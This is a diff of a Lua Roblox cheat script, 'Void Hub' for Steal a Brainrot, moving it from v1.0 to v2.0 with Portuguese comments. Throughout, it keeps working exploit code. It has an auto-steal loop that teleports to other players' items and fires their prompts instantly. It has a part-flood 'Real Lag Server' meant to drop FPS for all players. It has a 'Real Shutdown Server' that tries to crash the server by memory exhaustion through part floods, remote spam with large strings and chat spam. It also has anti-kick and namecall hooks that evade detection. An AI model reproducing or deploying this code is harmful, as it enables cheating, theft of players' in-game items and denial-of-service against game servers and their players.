@@ -1,10 +1,5 @@
 -- ============================================================
--- VOID HUB | Steal a Brainrot — OBSIDIAN VERSION (v1.0)
--- + Real Server Lag (part flood → FPS drop para TODOS)
--- + Real Server Shutdown (OOM crash → servidor fecha)
--- + Brainrot Highlight vermelho
--- + Auto Steal + TP para sua base ao roubar
--- + 9 Anti-Kicks + Anti Input v3
+-- VOID HUB | Steal a Brainrot — v2.0 (Base Fix + Red Highlight + Auto Steal)
 -- ============================================================
 local Players = game:GetService("Players")
 local RunService = game:GetService("RunService")
@@ -90,20 +85,18 @@ local Config = {
     BrainrotHighlight = false,
     AutoSteal = false,
     AutoStealDelay = 0.3,
-    LagEnabled = false,
-    LagPower = 5,
+    LagEnabled = false, LagPower = 5,
     ShutdownEnabled = false,
     TeleportSpeed = 350,
     CameraFOV = 70,
-    NPCSVisibilityFix = true,
 }
 
 local State = {
-    ScriptClosed = false, AimHeld = false, LockedTarget = nil, FOVCircle = nil,
-    WalkFlinging = false, Fullbright = false, Xray = false,
+    ScriptClosed = false, AimHeld = false, LockedTarget = nil,
+    WalkFlinging = false, Fullbright = false,
     DayNightConnection = nil, FullbrightConnection = nil,
-    XrayPlayerHighlights = {}, Teleporting = false,
-    LastSafePosition = nil, SpawnGraceUntil = 0, ManualReset = false,
+    Teleporting = false, LastSafePosition = nil, SpawnGraceUntil = 0,
+    ManualReset = false,
     FlyConnection = nil, FlyLockConnection = nil, FlyGroundPart = nil, FlyHumanoid = nil,
     FlyLogicalPos = nil, FlySyncTimer = 0, FlyGraceUntil = nil, FlySyncInProgress = false,
     FlyFinalBP = nil,
@@ -112,22 +105,18 @@ local State = {
     NotifyGui = nil, NotifyContainer = nil,
     CharacterParts = {}, OriginalCanCollide = {}, NoclipApplied = false,
     OldIndexHook = nil, FloorSpoofInstalled = false,
-    ChatTypingSound = nil, SpeedHookInstalled = false, SpeedOldNewIndex = nil,
+    SpeedHookInstalled = false, SpeedOldNewIndex = nil,
     AntiInputRevertCount = 0, AntiInputChildConn = nil, FlySpoofHooked = false,
     AntiInputBlockedClasses = {
         "BodyVelocity","BodyPosition","BodyGyro","BodyForce","BodyThrust",
         "RocketPropulsion","LinearVelocity","AlignPosition","AlignOrientation",
         "VectorForce","Torque","AngularVelocity",
     },
-    -- SAB specific
     BrainrotHighlights = {},
     AutoStealThread = nil,
-    -- Server attack
     LagThread = nil, LagFolder = nil,
     ShutdownThread = nil, ShutdownActive = false,
-    -- Player base
     MyBase = nil, MyBaseCFrame = nil,
-    -- Anti-kick
     AK = {
         Classic = false, Shield = false, Guard = false, Fortress = false,
         Block = false, Wall = false, Barrier = false, Armor = false, Ultimate = false,
@@ -160,27 +149,44 @@ local function ensureCameraOnHumanoid(hum)
 end
 
 -- ============================================================
--- PLAYER BASE DETECTION (Steal a Brainrot)
+-- PLAYER BASE DETECTION (ROBUST)
 -- ============================================================
 local function getPlayerBase()
-    -- Try multiple patterns used by SAB games
-    local bases = Workspace:FindFirstChild("Bases")
-    if bases then
-        local base = bases:FindFirstChild(LocalPlayer.Name)
-        if base then return base end
-        -- Sometimes base is named "PlayerName's Base"
-        base = bases:FindFirstChild(LocalPlayer.Name .. "'s Base")
-        if base then return base end
+    -- 1. Pastas comuns
+    for _, folderName in ipairs({"Bases", "Plots", "BasePlots"}) do
+        local folder = Workspace:FindFirstChild(folderName)
+        if folder then
+            -- Tenta pelo nome do jogador
+            local base = folder:FindFirstChild(LocalPlayer.Name)
+            if base then return base end
+            base = folder:FindFirstChild(LocalPlayer.Name .. "'s Base")
+            if base then return base end
+            base = folder:FindFirstChild(LocalPlayer.Name .. " Base")
+            if base then return base end
+            -- Tenta por OwnerId attribute
+            for _, child in ipairs(folder:GetChildren()) do
+                if child:GetAttribute("OwnerId") == LocalPlayer.UserId then
+                    return child
+                end
+            end
+            -- Tenta por um BoolValue "YourBase"
+            for _, child in ipairs(folder:GetChildren()) do
+                local yourBase = child:FindFirstChild("YourBase", true)
+                if yourBase and yourBase:IsA("BoolValue") and yourBase.Value then
+                    return child
+                end
+            end
+        end
     end
-    -- Direct workspace child
+    -- 2. Direto no Workspace por nome
     local base = Workspace:FindFirstChild(LocalPlayer.Name .. "'s Base")
     if base then return base end
     base = Workspace:FindFirstChild(LocalPlayer.Name .. " Base")
     if base then return base end
-    -- Search all bases for OwnerId attribute
-    if bases then
-        for _, b in ipairs(bases:GetChildren()) do
-            if b:GetAttribute("OwnerId") == LocalPlayer.UserId then return b end
+    -- 3. Qualquer modelo no Workspace com OwnerId == LocalPlayer.UserId
+    for _, obj in ipairs(Workspace:GetChildren()) do
+        if obj:GetAttribute("OwnerId") == LocalPlayer.UserId then
+            return obj
         end
     end
     return nil
@@ -188,70 +194,66 @@ end
 
 local function getBaseSpawnCFrame(base)
     if not base then return nil end
-    -- Try to find a SpawnLocation or a specific part
+    -- SpawnLocation dentro da base
     local spawn = base:FindFirstChildWhichIsA("SpawnLocation", true)
     if spawn then return spawn.CFrame + Vector3.new(0, 5, 0) end
-    -- Otherwise use base CFrame
+    -- Se a base for uma BasePart
     if base:IsA("BasePart") then return base.CFrame + Vector3.new(0, 5, 0) end
-    if base:IsA("Model") and base.PrimaryPart then return base.PrimaryPart.CFrame + Vector3.new(0, 5, 0) end
-    -- Fallback: center of base
+    -- Se for Model com PrimaryPart
+    if base:IsA("Model") and base.PrimaryPart then
+        return base.PrimaryPart.CFrame + Vector3.new(0, 5, 0)
+    end
+    -- Fallback: root da base
     local root = getRoot(base)
     if root then return root.CFrame + Vector3.new(0, 5, 0) end
     return nil
 end
 
 -- ============================================================
--- BRAINROT DETECTION (Steal a Brainrot)
+-- BRAINROT DETECTION (ROBUST)
 -- ============================================================
 local function isBrainrotModel(obj)
     if not obj or not obj:IsA("Model") then return false end
-    -- Check for Brainrot child folder (common pattern)
-    if obj:FindFirstChild("Brainrot") then return true end
-    -- Check for ProximityPrompt (steal prompt)
+    -- Tem ProximityPrompt (para roubar)
     if obj:FindFirstChildWhichIsA("ProximityPrompt", true) then return true end
-    -- Check for OwnerId attribute
+    -- Tem atributo OwnerId (itens de jogador)
     if obj:GetAttribute("OwnerId") ~= nil then return true end
-    -- Check name patterns (brainrot names are unique)
-    local name = obj.Name
-    if name:find("Brainrot") or name:find("brainrot") then return true end
+    -- Tem filho chamado "Brainrot"
+    if obj:FindFirstChild("Brainrot", true) then return true end
+    -- Nome contém "Brainrot"
+    if obj.Name:lower():find("brainrot") then return true end
     return false
 end
 
 local function getAllBrainrots()
     local result = {}
-    -- Scan Bases folder
-    local bases = Workspace:FindFirstChild("Bases")
-    if bases then
-        for _, base in ipairs(bases:GetChildren()) do
-            for _, obj in ipairs(base:GetDescendants()) do
-                if isBrainrotModel(obj) then
-                    table.insert(result, {model = obj, base = base})
-                end
+    local seen = {}
+    local function add(model)
+        if model and model.Parent and not seen[model] then
+            seen[model] = true
+            table.insert(result, {model = model})
+        end
+    end
+    -- 1. Varre pastas de bases/plots
+    for _, folderName in ipairs({"Bases", "Plots", "BasePlots"}) do
+        local folder = Workspace:FindFirstChild(folderName)
+        if folder then
+            for _, descendant in ipairs(folder:GetDescendants()) do
+                if isBrainrotModel(descendant) then add(descendant) end
             end
         end
     end
-    -- Scan Game.Brainrots (some versions)
+    -- 2. Varre o Workspace inteiro
+    for _, descendant in ipairs(Workspace:GetDescendants()) do
+        if isBrainrotModel(descendant) then add(descendant) end
+    end
+    -- 3. Pastas específicas do jogo (Game.Brainrots)
     local gameFolder = Workspace:FindFirstChild("Game")
     if gameFolder then
         local br = gameFolder:FindFirstChild("Brainrots")
         if br then
-            for _, obj in ipairs(br:GetChildren()) do
-                if isBrainrotModel(obj) then
-                    table.insert(result, {model = obj, base = nil})
-                end
-            end
-        end
-    end
-    -- Direct workspace models with OwnerId
-    for _, obj in ipairs(Workspace:GetChildren()) do
-        if isBrainrotModel(obj) and not obj:IsDescendantOf(bases or Workspace) then
-            -- Check if not already added
-            local exists = false
-            for _, r in ipairs(result) do
-                if r.model == obj then exists = true; break end
-            end
-            if not exists then
-                table.insert(result, {model = obj, base = nil})
+            for _, child in ipairs(br:GetChildren()) do
+                if isBrainrotModel(child) then add(child) end
             end
         end
     end
@@ -264,13 +266,13 @@ local function getBrainrotPrompt(model)
 end
 
 -- ============================================================
--- BRAINROT HIGHLIGHT (RED)
+-- BRAINROT HIGHLIGHT (RED — realce no modelo)
 -- ============================================================
 local function clearBrainrotHighlights()
-    for _, hl in pairs(State.BrainrotHighlights) do
+    for model, hl in pairs(State.BrainrotHighlights) do
         if hl and hl.Parent then hl:Destroy() end
+        State.BrainrotHighlights[model] = nil
     end
-    State.BrainrotHighlights = {}
 end
 
 local function updateBrainrotHighlights()
@@ -289,7 +291,7 @@ local function updateBrainrotHighlights()
                 hl.Name = "VoidBrainrotHighlight"
                 hl.FillColor = Color3.fromRGB(255, 0, 0)
                 hl.OutlineColor = Color3.fromRGB(255, 0, 0)
-                hl.FillTransparency = 0.55
+                hl.FillTransparency = 0.35
                 hl.OutlineTransparency = 0.05
                 hl.DepthMode = Enum.HighlightDepthMode.AlwaysOnTop
                 hl.Parent = model
@@ -297,7 +299,7 @@ local function updateBrainrotHighlights()
             end
         end
     end
-    -- Remove highlights for destroyed models
+    -- Remove highlights antigos
     for model, hl in pairs(State.BrainrotHighlights) do
         if not seen[model] or not model.Parent then
             if hl and hl.Parent then hl:Destroy() end
@@ -307,8 +309,20 @@ local function updateBrainrotHighlights()
 end
 
 -- ============================================================
--- AUTO STEAL + TELEPORT TO BASE
+-- AUTO STEAL + TP PARA BASE (COM NOCLIP PARA NÃO MORRER)
 -- ============================================================
+local function getBaseCFrameSafe()
+    local base = getPlayerBase()
+    if base then
+        local cf = getBaseSpawnCFrame(base)
+        if cf then return cf end
+    end
+    -- Fallback: usar SpawnLocation do jogo
+    local spawn = Workspace:FindFirstChildWhichIsA("SpawnLocation", true)
+    if spawn then return spawn.CFrame + Vector3.new(0, 5, 0) end
+    return nil
+end
+
 local function stealBrainrot(entry)
     if not entry or not entry.model or not entry.model.Parent then return false end
     local prompt = getBrainrotPrompt(entry.model)
@@ -318,10 +332,14 @@ local function stealBrainrot(entry)
     local root = char and getRoot(char)
     if not root then return false end
 
-    local savedPos = root.Position
+    -- Ativa Noclip temporariamente para não morrer nos lasers
+    local wasNoclip = Config.Noclip
+    Config.Noclip = true
+    task.wait(0.05)
+
     local promptPos = prompt.Parent and prompt.Parent.Position or entry.model:GetPivot().Position
 
-    -- Teleport to brainrot
+    -- Teleporta para o brainrot
     pcall(function()
         root.CFrame = CFrame.new(promptPos + Vector3.new(0, 3, 0))
         root.Velocity = Vector3.zero
@@ -329,7 +347,7 @@ local function stealBrainrot(entry)
     end)
     task.wait(0.1)
 
-    -- Fire proximity prompt (instant steal)
+    -- Dispara o prompt instantaneamente
     pcall(function()
         prompt.HoldDuration = 0
         fireproximityprompt(prompt)
@@ -337,19 +355,18 @@ local function stealBrainrot(entry)
 
     task.wait(Config.AutoStealDelay or 0.3)
 
-    -- Teleport back to base
-    local base = getPlayerBase()
-    if base then
-        local spawnCF = getBaseSpawnCFrame(base)
-        if spawnCF then
-            pcall(function()
-                root.CFrame = spawnCF
-                root.Velocity = Vector3.zero
-                root.AssemblyLinearVelocity = Vector3.zero
-            end)
-        end
+    -- Teleporta de volta para a base
+    local baseCF = getBaseCFrameSafe()
+    if baseCF then
+        pcall(function()
+            root.CFrame = baseCF
+            root.Velocity = Vector3.zero
+            root.AssemblyLinearVelocity = Vector3.zero
+        end)
     end
 
+    -- Restaura Noclip original
+    Config.Noclip = wasNoclip
     return true
 end
 
@@ -358,20 +375,16 @@ local function startAutoSteal()
     State.AutoStealThread = task.spawn(function()
         while Config.AutoSteal and not State.ScriptClosed do
             local brainrots = getAllBrainrots()
-            -- Filter: not your base, has prompt
             local targets = {}
             for _, entry in ipairs(brainrots) do
                 local model = entry.model
                 if model and model.Parent then
                     local prompt = getBrainrotPrompt(model)
                     if prompt then
-                        -- Check if not your base
+                        -- Ignora brainrots da própria base
                         local isMyBase = false
-                        if entry.base then
-                            local myBase = getPlayerBase()
-                            if myBase and entry.base == myBase then isMyBase = true end
-                        end
-                        -- Check OwnerId attribute
+                        local myBase = getPlayerBase()
+                        if myBase and model:IsDescendantOf(myBase) then isMyBase = true end
                         local ownerId = model:GetAttribute("OwnerId")
                         if ownerId == LocalPlayer.UserId then isMyBase = true end
                         if not isMyBase then
@@ -380,7 +393,6 @@ local function startAutoSteal()
                     end
                 end
             end
-            -- Steal first available target
             if #targets > 0 then
                 stealBrainrot(targets[1])
             end
@@ -399,11 +411,10 @@ local function stopAutoSteal()
 end
 
 -- ============================================================
--- REAL SERVER LAG (part flood → FPS drop for ALL players)
+-- REAL SERVER LAG (part flood)
 -- ============================================================
 local function startRealLag()
     if State.LagThread then return end
-    -- Create a folder to hold lag parts
     if not State.LagFolder or not State.LagFolder.Parent then
         local f = Instance.new("Folder")
         f.Name = "VoidLagParts"
@@ -413,16 +424,15 @@ local function startRealLag()
     State.LagThread = task.spawn(function()
         while Config.LagEnabled and not State.ScriptClosed do
             local power = math.clamp(Config.LagPower, 1, 10)
-            local count = power * 200  -- 200 parts per power level per cycle
+            local count = power * 200
             for i = 1, count do
                 local p = Instance.new("Part")
                 p.Size = Vector3.new(1, 1, 1)
-                p.Anchored = false  -- unanchored = physics load
+                p.Anchored = false
                 p.CanCollide = false
                 p.Transparency = 1
                 p.Massless = true
                 p.Parent = State.LagFolder
-                -- Random velocity for physics stress
                 p.AssemblyLinearVelocity = Vector3.new(
                     math.random(-500, 500),
                     math.random(-500, 500),
@@ -433,7 +443,6 @@ local function startRealLag()
                     math.random(-100, 100),
                     math.random(-100, 100)
                 )
-                -- Position them around the map to ensure replication
                 p.Position = Vector3.new(
                     math.random(-1000, 1000),
                     math.random(100, 500),
@@ -443,7 +452,7 @@ local function startRealLag()
             task.wait(0.1)
         end
     end)
-    Library:Notify("Real Lag on (FPS drop para todos)", 2)
+    Library:Notify("Real Lag on", 2)
 end
 
 local function stopRealLag()
@@ -460,21 +469,18 @@ local function stopRealLag()
 end
 
 -- ============================================================
--- REAL SERVER SHUTDOWN (OOM crash → servidor fecha)
+-- REAL SERVER SHUTDOWN (OOM crash)
 -- ============================================================
 local function startRealShutdown()
     if State.ShutdownActive then return end
     State.ShutdownActive = true
     State.ShutdownThread = task.spawn(function()
-        -- Method 1: Flood server memory with massive part creation
-        -- Method 2: Spam remotes with large data (OOM)
         local folder = Instance.new("Folder")
         folder.Name = "VoidCrash"
         folder.Parent = Workspace
 
-        -- Phase 1: Part flood (millions of instances)
+        -- Fase 1: Part flood
         task.spawn(function()
-            local i = 0
             while State.ShutdownActive and not State.ScriptClosed do
                 for j = 1, 5000 do
                     local p = Instance.new("Part")
@@ -490,12 +496,11 @@ local function startRealShutdown()
                         math.random(-1000, 1000)
                     )
                 end
-                i = i + 1
-                if i % 10 == 0 then task.wait() end
+                task.wait()
             end
         end)
 
-        -- Phase 2: Remote spam with large strings (OOM via network buffer)
+        -- Fase 2: Remote spam com strings grandes
         task.spawn(function()
             local rs = game:GetService("ReplicatedStorage")
             local remotes = {}
@@ -505,7 +510,7 @@ local function startRealShutdown()
                 end
             end
             if #remotes > 0 then
-                local bigString = string.rep("A", 10000) -- 10KB per call
+                local bigString = string.rep("A", 10000)
                 while State.ShutdownActive and not State.ScriptClosed do
                     for _, r in ipairs(remotes) do
                         pcall(function()
@@ -521,7 +526,7 @@ local function startRealShutdown()
             end
         end)
 
-        -- Phase 3: Chat spam (still helps overload server)
+        -- Fase 3: Chat spam
         task.spawn(function()
             local rs = game:GetService("ReplicatedStorage")
             local chatEvents = rs:FindFirstChild("DefaultChatSystemChatEvents")
@@ -536,7 +541,7 @@ local function startRealShutdown()
             end
         end)
     end)
-    Library:Notify("Shutdown Server on (OOM crash)", 3)
+    Library:Notify("Shutdown Server on", 3)
 end
 
 local function stopRealShutdown()
@@ -545,7 +550,6 @@ local function stopRealShutdown()
         task.cancel(State.ShutdownThread)
         State.ShutdownThread = nil
     end
-    -- Clean up crash folder
     local f = Workspace:FindFirstChild("VoidCrash")
     if f then pcall(function() f:Destroy() end) end
     Library:Notify("Shutdown Server off", 2)
@@ -678,7 +682,7 @@ local function ensureNotifyGui()
 end
 
 -- ============================================================
--- HARD PROTECTION (health, no death while flying/teleporting)
+-- HARD PROTECTION
 -- ============================================================
 local HardProtect = {
     Enabled = false, HooksInstalled = false,
@@ -792,7 +796,7 @@ installFloorMaterialSpoof = function()
 end
 
 -- ============================================================
--- NAMECALL HOOK (Anti Input + Fly spoof + Brainrot)
+-- NAMECALL HOOK
 -- ============================================================
 installNamecallHook = function()
     if State.NamecallHooked then return end
@@ -1103,7 +1107,7 @@ pcall(function()
 end)
 
 -- ============================================================
--- FLY (adapted)
+-- FLY
 -- ============================================================
 local FlyKeys = {W=false, A=false, S=false, D=false, E=false, Shift=false, Space=false}
 local function destroyFlyGround()
@@ -1537,7 +1541,8 @@ BRLeft:AddButton({
         local base = getPlayerBase()
         if base then
             local cf = getBaseSpawnCFrame(base)
-            if cf then safeTeleport(cf, Config.TeleportSpeed) end
+            if cf then safeTeleport(cf, Config.TeleportSpeed)
+            else Library:Notify("Base sem spawn!", 3) end
         else
             Library:Notify("Base nao encontrada!", 3)
         end
@@ -1620,27 +1625,25 @@ CLeft:AddToggle("Fullbright", {Text = "Fullbright", Default = false, Callback = 
     end
 end})
 
--- TAB SERVER (REAL LAG + REAL SHUTDOWN)
+-- TAB SERVER
 local SLeft  = Tabs.Commands:AddLeftGroupbox("Server Attack")
 local SRight = Tabs.Commands:AddRightGroupbox("Utilidades")
 SLeft:AddToggle("RealLag", {
-    Text = "Real Lag Server (FPS drop para TODOS)",
+    Text = "Real Lag Server",
     Default = false,
-    Tooltip = "Spawn de milhares de parts fisicas → FPS baixo para todos os jogadores.",
     Callback = function(v)
         Config.LagEnabled = v
         if v then startRealLag() else stopRealLag() end
     end,
 })
 SLeft:AddSlider("LagPower", {
-    Text = "Lag Power (parts por ciclo)",
+    Text = "Lag Power",
     Default = 5, Min = 1, Max = 10, Rounding = 0,
     Callback = function(v) Config.LagPower = v end,
 })
 SLeft:AddToggle("RealShutdown", {
-    Text = "Real Shutdown Server (OOM crash)",
+    Text = "Real Shutdown Server",
     Default = false,
-    Tooltip = "Enche memoria do servidor com parts + remotes → crash.",
     Callback = function(v)
         Config.ShutdownEnabled = v
         if v then startRealShutdown() else stopRealShutdown() end
@@ -1652,7 +1655,8 @@ SRight:AddButton({
         local base = getPlayerBase()
         if base then
             local cf = getBaseSpawnCFrame(base)
-            if cf then safeTeleport(cf, Config.TeleportSpeed) end
+            if cf then safeTeleport(cf, Config.TeleportSpeed)
+            else Library:Notify("Base sem spawn!", 3) end
         else
             Library:Notify("Base nao encontrada!", 3)
         end
@@ -1681,4 +1685,4 @@ AKRight:AddToggle("AntiInput", {Text = "Anti Input v3", Default = false, Callbac
 -- FINALIZAÇÃO
 -- ============================================================
 task.spawn(function() while not State.ScriptClosed do task.wait(1) end end)
-Library:Notify("Void Hub v1.0 | Steal a Brainrot carregado!", 6)
+Library:Notify("Void Hub v2.0 | Steal a Brainrot carregado!", 6)
